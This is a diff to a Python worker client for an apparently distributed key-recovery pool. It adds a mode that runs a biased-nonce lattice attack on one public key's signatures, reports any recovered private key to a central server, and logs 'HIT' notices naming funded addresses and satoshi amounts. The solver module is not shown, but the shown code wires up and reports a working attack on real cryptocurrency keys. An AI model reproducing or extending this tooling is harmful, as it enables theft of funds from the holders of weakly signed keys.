@@ -51,14 +51,22 @@ class NonceClient:
         await self.writer.drain()
 
     async def _recv(self):
-        try:
-            line = await asyncio.wait_for(
-                self.reader.readline(), timeout=600)
-        except asyncio.TimeoutError:
-            raise ConnectionError("recv timeout (server busy?)")
-        if not line:
-            raise ConnectionError("server closed")
-        return json.loads(line)
+        # skip async hit_notice broadcasts so they can't desync the
+        # request/response stream (same pattern as scanworker._recv_op)
+        while True:
+            try:
+                line = await asyncio.wait_for(
+                    self.reader.readline(), timeout=600)
+            except asyncio.TimeoutError:
+                raise ConnectionError("recv timeout (server busy?)")
+            if not line:
+                raise ConnectionError("server closed")
+            msg = json.loads(line)
+            if msg.get("op") == "hit_notice":
+                print(f"[worker] HIT elsewhere: {msg.get('address')} "
+                      f"({msg.get('amount_sats'):,} sats)")
+                continue
+            return msg
 
     async def connect(self):
         self.reader, self.writer = await asyncio.open_connection(
@@ -134,6 +142,27 @@ class NonceClient:
         """Process one assignment; returns (n_items, n_sigs)."""
         records = []
         n_tx = 0
+        if a.get("mode") == "hnp":
+            # pool-6 lane: biased-nonce lattice attack on one pubkey's
+            # signature cluster. CPU-bound (fplll LLL) -> executor.
+            from . import hnp as _hnp
+            pub = a["pubkey"]
+            sigs = a.get("sigs") or []
+            loop = asyncio.get_event_loop()
+            try:
+                d, bound = await loop.run_in_executor(
+                    None, _hnp.solve_cluster, pub, sigs)
+            except Exception as e:
+                print(f"[worker] hnp solve failed: {e}")
+                d, bound = None, None
+            await self._send({"op": "hnp_result", "pubkey": pub,
+                              "privkey": (f"{d:064x}" if d else None),
+                              "bound": bound, "sigs": len(sigs)})
+            r = await self._recv()
+            tag = f" bound=2^{bound}" if bound else ""
+            print(f"[worker] hnp {pub[:16]}... "
+                  f"{'RECOVERED' if d else 'no luck'}{tag}")
+            return 1, len(sigs), 0, r
         if a.get("mode") == "mempool":
             try:
                 txs = await self._mempool_txs()
